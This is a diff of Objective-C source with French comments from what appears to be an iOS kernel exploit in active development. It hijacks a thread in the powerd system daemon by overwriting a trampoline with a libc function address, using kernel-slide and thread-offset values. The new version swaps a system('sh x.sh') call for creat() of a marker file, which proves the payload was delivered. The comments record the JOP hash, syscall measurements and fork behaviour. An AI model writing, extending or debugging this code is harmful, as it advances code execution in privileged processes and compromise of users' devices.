@@ -1939,7 +1939,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v203 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v204 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -2015,7 +2015,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S39 (v203): sans ecriture de lr (le hash JOP couvre lr) =====
+        // ===== S39 (v204): trampoline = creat, diagnostic decisif de la livraison =====
         //
         // v200 a mesure l'appel systeme du fil de powerd :
         //   S37_SYSCALL pc=0x245f091e4 m24=d2803350 m28=d4001001
@@ -2059,6 +2059,15 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         // cpsr, et le fork n'ecrit que x[18..28] et l'etat NEON.  Les runs
         // precedents ne paniquaient pas parce que le fil ne se reveillait
         // jamais : le contexte n'etait jamais valide.
+        //
+        // v204 : diagnostic decisif.  v203 a montre que le fil arme disparait
+        // et que le fichier de preuve est absent, sans qu'on puisse distinguer
+        // « la livraison n'a pas eu lieu » de « system() a echoue ».  On vise
+        // donc `creat` au lieu de `system` : aucune dependance au shell, et la
+        // charge utile est le CHEMIN d'un fichier que l'app peut verifier
+        // (access F_OK ne demande aucun droit de lecture).  Si le fichier
+        // existe, la livraison est prouvee et le probleme est system/posix_spawn ;
+        // s'il n'existe pas, c'est la livraison elle-meme qui echoue.
         {
             int (^wF2B)(uint64_t, uint64_t) = ^int(uint64_t a, uint64_t v) {
                 for (int i = 0; i < 5; i++) {
@@ -2093,6 +2102,9 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             NSString *scriptPath = [docDir
                 stringByAppendingPathComponent:@"x.sh"];
             NSString *proofPath = [docDir stringByAppendingPathComponent:@"r"];
+            // v204 : fichier temoin de la livraison.  creat(path, mode)
+            // le cree ; access(F_OK) suffit a l'app pour le voir.
+            NSString *deliveredPath = [docDir stringByAppendingPathComponent:@"DELIVERED"];
             if (inject) {
                 [[NSFileManager defaultManager] removeItemAtPath:proofPath
                                                           error:nil];
@@ -2327,7 +2339,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     void *ex = dlsym(RTLD_DEFAULT, "_exit");
                     uint64_t exitAddr = ((uint64_t)(uintptr_t)ex) &
                         0x7fffffffffULL;
-                    void *sy = dlsym(RTLD_DEFAULT, "system");
+                    void *sy = dlsym(RTLD_DEFAULT, "creat");
                     uint64_t systemAddr = ((uint64_t)(uintptr_t)sy) &
                         0x7fffffffffULL;
                     uint64_t mySlide = 0, tgSlide = 0;
@@ -2352,8 +2364,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     int wTramp0 = wF2B(trampAddr, targetSystem);
                     b1bOps++;
                     char cmd[200] = {0};
-                    snprintf(cmd, sizeof(cmd), "sh %s",
-                             scriptPath.fileSystemRepresentation);
+                    snprintf(cmd, sizeof(cmd), "%s",
+                             deliveredPath.fileSystemRepresentation);
                     size_t cmdLen = strlen(cmd);
                     int nq = (int)((cmdLen + 1 + 7) / 8);
                     if (nq > 25) nq = 25;
@@ -2546,6 +2558,14 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 }
 
                 // ---------- 8) la preuve ----------
+                {
+                    int ex = access(
+                        deliveredPath.fileSystemRepresentation, F_OK);
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S39_DELIVERED present=%d errno=%d "
+                        @"chemin=%@", (ex == 0) ? 1 : 0, errno,
+                        deliveredPath]];
+                }
                 NSString *content = nil;
                 if (proofPath) {
                     content = [NSString stringWithContentsOfFile:proofPath
